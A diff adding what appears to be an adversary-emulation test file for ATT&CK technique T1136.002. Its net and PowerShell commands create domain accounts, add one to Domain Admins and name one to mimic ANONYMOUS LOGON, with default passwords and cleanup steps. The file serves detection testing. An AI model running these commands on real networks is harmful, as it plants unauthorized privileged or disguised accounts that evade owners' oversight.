@@ -1,0 +1,87 @@
+technique_id: T1136.002
+name: 'Create Account: Domain Account'
+platform: windows
+tests:
+- name: Create a new Windows domain admin user
+  description: Creates a new domain admin user in a command prompt.
+  command: 'net user "#{username}" "#{password}" /add /domain
+
+    net group "#{group}" "#{username}" /add /domain
+
+    '
+  cleanup: 'net user "#{username}" >nul 2>&1 /del /domain
+
+    '
+  input_arguments:
+    username:
+      description: Username of the user to create
+      type: string
+      default: T1136.002_Admin
+    password:
+      description: Password of the user to create
+      type: string
+      default: T1136_pass123!
+    group:
+      description: Domain administrator group to which add the user to
+      type: string
+      default: Domain Admins
+- name: Create a new account similar to ANONYMOUS LOGON
+  description: Create a new account similar to ANONYMOUS LOGON in a command prompt.
+  command: 'net user "#{username}" "#{password}" /add /domain
+
+    '
+  cleanup: 'net user "#{username}" >nul 2>&1 /del /domain
+
+    '
+  input_arguments:
+    username:
+      description: Username of the user to create
+      type: string
+      default: ANONYMOUS  LOGON
+    password:
+      description: Password of the user to create
+      type: string
+      default: T1136_pass123!
+- name: Create a new Domain Account using PowerShell
+  description: Creates a new Domain User using the credentials of the Current User
+  command: '$SamAccountName = ''#{username}''
+
+    $AccountPassword = ConvertTo-SecureString ''#{password}'' -AsPlainText -Force
+
+    Add-Type -AssemblyName System.DirectoryServices.AccountManagement
+
+    $Context = New-Object -TypeName System.DirectoryServices.AccountManagement.PrincipalContext
+    -ArgumentList ([System.DirectoryServices.AccountManagement.ContextType]::Domain)
+
+    $User = New-Object -TypeName System.DirectoryServices.AccountManagement.UserPrincipal
+    -ArgumentList ($Context)
+
+    $User.SamAccountName = $SamAccountName
+
+    $TempCred = New-Object System.Management.Automation.PSCredential(''a'', $AccountPassword)
+
+    $User.SetPassword($TempCred.GetNetworkCredential().Password)
+
+    $User.Enabled = $True
+
+    $User.PasswordNotRequired = $False
+
+    $User.DisplayName = $SamAccountName
+
+    $User.Save()
+
+    $User
+
+    '
+  cleanup: 'cmd /c "net user #{username} /del >nul 2>&1"
+
+    '
+  input_arguments:
+    username:
+      description: Name of the Account to be created
+      type: string
+      default: T1136.002_Admin
+    password:
+      description: Password of the Account to be created
+      type: string
+      default: T1136_pass123!
